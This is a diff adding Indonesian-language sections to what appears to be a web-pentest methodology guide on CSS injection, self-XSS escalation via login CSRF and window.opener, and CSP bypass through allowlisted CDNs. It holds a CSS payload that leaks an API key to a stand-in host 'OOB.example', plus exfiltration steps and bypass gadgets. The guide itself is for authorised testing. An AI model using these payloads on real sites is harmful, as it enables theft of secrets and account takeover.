@@ -216,6 +216,17 @@ print("\n".join(
 # this removes the "static input, one char" limitation.
 ```
 
+**Breakout umum.** Injeksi sering masuk di dalam nilai properti (`font-family: '<%- font %>'`)
+dengan filter hanya `<>`. Tutup string + blok, sisipkan rule, komentari sisanya:
+
+```css
+',arial; } div[data-internal-api-key^="sk_a"] { background-image: url('https://OOB.example/l?c=a'); } /*
+```
+
+Kirim semua kandidat karakter sekaligus (satu rule per karakter); hanya yang cocok yang
+memanggil OOB. Pengiriman ke korban: fitur yang membuat user lain/admin merender setting
+milikmu (report profile, preview tema, email template).
+
 > Validation: the proof is **OOB hits**, not a rendered color. Stand up a Collaborator / request-bin and show one hit per correct character forming the real token, then demonstrate using that token in a state-changing CSRF request. No OOB callback = no finding (a 0-byte image or CSP-blocked request looks identical to success in DevTools).
 
 ---
@@ -313,6 +324,51 @@ tanda kurung, kurung siku, backtick, `onerror=`, `<`, `data:` diblokir:
 
 ---
 
+## Phase 8 — Self-XSS → SOME + login CSRF
+
+Self-XSS (hanya tampil di akun sendiri) bisa dinaikkan bila login form tanpa CSRF token
+**dan** data rahasia korban ada di halaman same-origin (`/api/me`, `/settings`).
+
+**SOME (Same-Origin Method Execution).** Jendela yang dibuka lewat `window.open` bisa
+mengakses `window.opener` bila same-origin. Urutan:
+
+1. Halaman attacker (jendela A) menjalankan `window.open('/2')` lalu
+   `location = 'https://target/api/me'` — A kini memuat data korban **dengan sesi korban**.
+2. Jendela B (`/2`, milik attacker) menunggu ±100–500 ms, lalu submit form login-CSRF ke
+   akun attacker yang membawa payload self-XSS (mis. di `username`).
+3. B kini di origin target dengan sesi attacker, XSS jalan, dan membaca
+   `window.opener.document.body.innerHTML` (A masih memuat data korban) → kirim ke OOB.
+
+Variasi: anak mendengarkan `postMessage`, atau data dibaca sebelum login-CSRF lalu disimpan
+ke field milik attacker (`fetch` halaman rahasia → login-CSRF → `update-message` berisi
+HTML itu) — bekerja juga di bawah CSP `connect-src 'self'`.
+
+**Bukti:** OOB berisi marker data akun uji korban (akun kedua milikmu), control tanpa
+login-CSRF (self-XSS tak menjangkau korban). Akun uji saja; jangan memakai akun pihak lain.
+
+---
+
+## Phase 9 — CSP bypass via origin yang di-allowlist
+
+Baca CSP live dulu. Origin pihak ketiga di `script-src`/`default-src` = sumber gadget:
+
+| Allowlist | Gadget |
+|---|---|
+| `cdn.jsdelivr.net` | `https://cdn.jsdelivr.net/gh/<user>/<repo>@<branch>/x.js` — file dari repo GitHub publik mana pun (juga `npm/<pkg>`) |
+| `cdnjs.cloudflare.com` | tak bisa upload, tapi muat framework yang mengeksekusi atribut: AlpineJS `<script src=…/alpinejs/3.x/cdn.min.js defer></script><div x-data x-init="…">`; AngularJS 1.x `ng-app` + `{{constructor.constructor('…')()}}` |
+| `unpkg.com`, `*.googleapis.com`, `*.gstatic.com` | paket npm sendiri / JSONP / AngularJS lama |
+| `'unsafe-eval'` + framework di halaman | CSTI (`Phase 6`) |
+
+Filter yang membuang isi `<script>…</script>` tetapi mengizinkan `<script src>` dan
+atribut bebas pada `<div>` → kombinasi di atas. Exfil saat `connect-src 'self'`:
+lakukan aksi same-origin atas nama korban (upload, approve, ubah setting) atau simpan hasil
+ke objek milik attacker; jangan klaim exfil eksternal yang diblokir CSP.
+
+**Bukti:** repo/paket gadget milikmu bernama `poc-<handle>-<ts>`, request ke allowlist
+tercatat di Network, dan efek same-origin terbukti. Hapus repo/paket setelah laporan.
+
+---
+
 ## Chain Table
 
 | DOM finding | Chain to | Impact |
@@ -324,6 +380,9 @@ tanda kurung, kurung siku, backtick, `onerror=`, `<`, `data:` diblokir:
 | Same-origin Service Worker via XSS | intercept all in-scope fetch + auth headers | Persistent ATO (Critical) |
 | dangerouslySetInnerHTML, no sanitizer | stored DOM-XSS | XSS → ATO |
 | URL parser quirk (`lol:javascript:`) | `pathname` sanitizer → `location.href` | DOM XSS → token read → ATO |
+| Self-XSS + login CSRF tanpa token | SOME (`window.opener`) membaca halaman rahasia korban | Self-XSS → data/API key korban |
+| CSP allowlist CDN (jsDelivr/cdnjs) | gadget repo GitHub / AlpineJS `x-init` | XSS di bawah CSP → aksi admin same-origin |
+| CSS injection di nilai properti | `[attr^=x]` + `url(OOB)` | API key/CSRF token → endpoint privileged |
 
 ---
 
